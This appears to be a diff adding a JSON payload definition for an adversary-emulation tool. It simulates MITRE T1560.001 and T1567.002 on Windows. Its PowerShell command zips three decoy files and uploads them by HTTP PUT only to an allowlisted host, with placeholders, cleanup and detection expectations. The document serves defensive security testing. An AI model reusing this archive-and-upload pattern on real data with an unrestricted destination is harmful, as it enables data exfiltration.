@@ -1,0 +1,76 @@
+{
+  "command_content": "$ErrorActionPreference='SilentlyContinue'; $ns=Join-Path $env:TEMP 'oaev-scattered-sim'; $wd=Join-Path $ns 'exfil'; $stage=Join-Path $wd 'stage'; New-Item -ItemType Directory -Force -Path $stage | Out-Null; 1..3 | ForEach-Object { Set-Content -LiteralPath (Join-Path $stage (\"decoy-$_.txt\")) -Value \"OAEV benign decoy content $_ - no secret\" -Encoding ascii }; $zip=Join-Path $wd 'decoy-stage.zip'; Compress-Archive -Path (Join-Path $stage '*.txt') -DestinationPath $zip -Force; Write-Output ('[+] T1560.001 DECOY_ARCHIVE=' + $zip); $skip='EXFIL_STATUS=upload skipped (destination not in allowlist)'; $d='#{exfil_destination}'.Trim(); $al='#{exfil_allowlist}'.Trim(); if([string]::IsNullOrWhiteSpace($d) -or $d -eq 'PLACEHOLDER_EXFIL_URL' -or [string]::IsNullOrWhiteSpace($al) -or $al -eq 'PLACEHOLDER_EXFIL_ALLOWLIST'){ Write-Output $skip; exit 0 }; $u=$null; if(-not [System.Uri]::TryCreate($d,[System.UriKind]::Absolute,[ref]$u) -or ($u.Scheme -ne 'http' -and $u.Scheme -ne 'https') -or -not [string]::IsNullOrEmpty($u.UserInfo)){ Write-Output $skip; exit 0 }; $h=$u.Host.ToLowerInvariant(); $allow=@($al -split '[,;\\s]+' | Where-Object { $_ } | ForEach-Object { $_.Trim().ToLowerInvariant() }); if([string]::IsNullOrWhiteSpace($h) -or ($allow -notcontains $h)){ Write-Output $skip; exit 0 }; try{ Invoke-WebRequest -Uri $u.AbsoluteUri -Method Put -InFile $zip -UseBasicParsing -TimeoutSec 30 | Out-Null; Write-Output 'EXFIL_STATUS=uploaded' } catch { Write-Output 'EXFIL_STATUS=attempt failed' }; exit 0",
+  "command_executor": "psh",
+  "payload_arguments": [
+    {
+      "default_value": "PLACEHOLDER_EXFIL_URL",
+      "description": "Destination URL (http/https) for the decoy archive upload. The upload is skipped until it is set to a non-placeholder value whose host is listed in exfil_allowlist.",
+      "key": "exfil_destination",
+      "type": "text"
+    },
+    {
+      "default_value": "PLACEHOLDER_EXFIL_ALLOWLIST",
+      "description": "Comma/semicolon-separated list of permitted destination hosts (exact, case-insensitive match on the URL host). The upload is skipped until it is set.",
+      "key": "exfil_allowlist",
+      "type": "text"
+    }
+  ],
+  "payload_attack_patterns": [
+    "T1560.001",
+    "T1567.002"
+  ],
+  "payload_cleanup_command": "$ns=Join-Path $env:TEMP 'oaev-scattered-sim'; $wd=Join-Path $ns 'exfil'; Remove-Item -LiteralPath (Join-Path $wd 'decoy-stage.zip') -Force -ErrorAction SilentlyContinue; Remove-Item -LiteralPath $wd -Recurse -Force -ErrorAction SilentlyContinue; if((Test-Path -LiteralPath $ns) -and -not (Get-ChildItem -LiteralPath $ns -Force -ErrorAction SilentlyContinue)){ Remove-Item -LiteralPath $ns -Force -ErrorAction SilentlyContinue }; Write-Output '[*] Cleanup: exfil folder and decoy archive removed'",
+  "payload_cleanup_executor": "psh",
+  "payload_description": "TLP:CLEAR. Exfiltration to cloud storage with a staged decoy archive (T1567.002 Exfiltration Over Web Service: Exfiltration to Cloud Storage; T1560.001 Archive Collected Data: Archive via Utility). Writes three small decoy text files under %TEMP%\\oaev-scattered-sim\\exfil\\stage and compresses them with Compress-Archive into decoy-stage.zip. Two arguments: exfil_destination (default PLACEHOLDER_EXFIL_URL) and exfil_allowlist (default PLACEHOLDER_EXFIL_ALLOWLIST; comma- or semicolon-separated list of permitted destination hosts). A single HTTP(S) PUT of the decoy archive is sent only when both arguments hold non-placeholder values and the host parsed from exfil_destination with [System.Uri] is an exact, case-insensitive member of exfil_allowlist; an unparsable URL, a non-HTTP(S) scheme, a URL carrying user info or a host outside the allowlist writes EXFIL_STATUS=upload skipped (destination not in allowlist) and exits 0. No auth header, no credentials, 30 s timeout. Cleanup removes the exfil folder, the decoy archive and the namespace folder when it is empty.",
+  "payload_domains": [
+    {
+      "domain_color": "#9933CC",
+      "domain_name": "Data Exfiltration"
+    }
+  ],
+  "payload_elevation_required": false,
+  "payload_execution_arch": "ALL_ARCHITECTURES",
+  "payload_expectations": [
+    "DETECTION",
+    "PREVENTION"
+  ],
+  "payload_expected_security_platforms": {
+    "DETECTION": [
+      "EDR",
+      "NDR",
+      "SIEM",
+      "XDR"
+    ],
+    "PREVENTION": [
+      "EDR",
+      "XDR"
+    ]
+  },
+  "payload_external_id": "1a84aed2-6a70-5d01-a1ae-21f15a67c000",
+  "payload_name": "Exfiltration to cloud storage - decoy, allowlist only",
+  "payload_output_parsers": [
+    {
+      "output_parser_contract_output_elements": [
+        {
+          "contract_output_element_is_finding": true,
+          "contract_output_element_key": "text",
+          "contract_output_element_name": "Text",
+          "contract_output_element_regex_groups": [
+            {
+              "regex_group_field": "text",
+              "regex_group_index_values": "$1$"
+            }
+          ],
+          "contract_output_element_rule": "EXFIL_STATUS=([^\\r\\n]+)",
+          "contract_output_element_type": "text"
+        }
+      ],
+      "output_parser_mode": "STDOUT",
+      "output_parser_type": "REGEX"
+    }
+  ],
+  "payload_platforms": [
+    "Windows"
+  ],
+  "payload_type": "Command"
+}
